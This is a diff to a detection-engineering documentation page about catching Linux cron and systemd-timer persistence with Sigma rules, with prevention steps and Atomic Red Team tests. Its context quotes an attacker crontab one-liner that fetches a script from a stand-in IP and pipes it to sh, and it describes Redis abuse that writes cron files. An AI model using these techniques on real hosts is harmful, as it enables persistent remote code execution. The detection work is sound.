@@ -9,6 +9,12 @@ Source: https://detection.studio/docs/deeper/cron-persistence
 > 2. Add `.timer` and `.service` files under any `systemd/system/` or `systemd/user/` directory, including `~/.config/systemd/user/`, which needs no root.
 > 3. Exclude your package managers and configuration management by full binary path in a [filter file](https://detection.studio/docs/filtering).
 
+## Logs to collect
+
+| Log | Setting |
+| --- | --- |
+| Linux file creation | Sysmon for Linux event 11, or an EDR sensor |
+
 ## Persistence without root
 
 Once an attacker has code execution as `www-data` through a web shell, they want a way back in that survives the next deploy. The usual answer is one line, `(crontab -l; echo '* * * * * curl -s http://203.0.113.10/u.sh | sh') | crontab -`, which needs no privileges because every user may own a crontab. A more careful operator writes a systemd user timer instead. `systemctl --user enable` plus `loginctl enable-linger` keeps it running after logout, and fewer teams look in `~/.config/systemd/user/` than in `crontab -l`.
@@ -26,7 +32,7 @@ Both leave the same trace on disk, a new file in a directory the scheduler reads
 
 The rule below is SigmaHQ's [New Cron File Created](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/file_event/file_event_lnx_susp_cron_file_created.yml), trimmed to its selections. It was written on Debian. The test events come from a mixed fleet of Ubuntu web servers and Red Hat database hosts.
 
-```sigma live exercise targets="splunk,esql,kusto@microsoft_xdr" focus="7-18"
+```sigma live exercise focus="7-18"
 title: New cron file created
 logsource:
   product: linux
@@ -60,9 +66,10 @@ The Red Hat crontab and the user timer both get through. The `dpkg` upgrade aler
 
 ## How to fix it
 
-Red Hat keeps user crontabs one level higher than Debian, directly in `/var/spool/cron/`, so matching that prefix covers both layouts and every user, root included. The systemd selection pairs a directory with a unit suffix, because `/etc/systemd/system/` also holds drop-in directories and symlinks that `systemctl enable` creates all day. Matching on `/systemd/user/` rather than a home directory matters because service accounts such as `postgres` have homes outside `/home`.
+> [!SUCCESS]- Show the answer
+> Red Hat keeps user crontabs one level higher than Debian, directly in `/var/spool/cron/`, so matching that prefix covers both layouts and every user, root included. The systemd selection pairs a directory with a unit suffix, because `/etc/systemd/system/` also holds drop-in directories and symlinks that `systemctl enable` creates all day. Matching on `/systemd/user/` rather than a home directory matters because service accounts such as `postgres` have homes outside `/home`.
 
-```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="7-23"
+```sigma live focus="7-23"
 title: Cron file or systemd timer created
 id: 5a1f6c2e-8b3d-4e7a-9c40-2f6d8e1b3a75
 logsource:
@@ -133,6 +140,21 @@ For a one-off hunt across hosts without a file sensor, you can list what already
 Elastic's [systemd timer hunt](https://github.com/elastic/detection-rules/blob/main/hunting/linux/queries/persistence_via_systemd_timers.toml) watches more directories than the timer row above. It adds `/etc/systemd/user/`, `/run/systemd/system/`, `~/.local/share/systemd/user/` and the generator directories such as `/etc/systemd/system-generators/`. A generator is a program systemd runs at boot to write units, so a file dropped there needs no `.timer` suffix at all. Elastic's `at` rule watches `/var/spool/cron/atjobs/` and `/var/spool/atjobs/`. The first sits under the spool prefix this page alerts on, the second doesn't.
 
 The writer can be a server process instead of a shell. Elastic's [RedisRaider rule](https://github.com/elastic/detection-rules/blob/main/rules/network/persistence_potential_redis_config_set_cron_persistence.toml) describes attackers pointing an exposed Redis server's `CONFIG SET dir` at `/etc/cron.d` or `/var/spool/cron`, setting `dbfilename`, storing the payload with `SET` and flushing it with `BGSAVE`. On a file sensor that shows up as a cron file written by `redis-server`, so add a selection for writers like `redis-server` and your web server at critical, outside the filter file. Datadog's report says the campaign gave the key a short expiry, so the Redis data itself may hold nothing by the time you look.
+
+## Prevention and testing
+
+Few service accounts need a crontab. List the ones that do in `/etc/cron.allow`, and `crontab` refuses the rest. It has no effect on systemd user timers, so keep the file rule on those directories.
+
+```bash
+echo root | sudo tee -a /etc/cron.allow
+```
+
+[Atomic Red Team](https://detection.studio/docs/detection-as-code/deployment#run-one-atomic-by-hand) runs on Linux through PowerShell. These two tests write `/etc/cron.d/persistevil` and a systemd service with its timer, and the fixed rule should alert on both.
+
+```powershell
+Invoke-AtomicTest T1053.003 -TestGuids 078e69eb-d9fb-450e-b9d0-2e118217c846
+Invoke-AtomicTest T1053.006 -TestGuids f4983098-bb13-44fb-9b2c-46149961807b
+```
 
 ## Sigma rules on GitHub
 
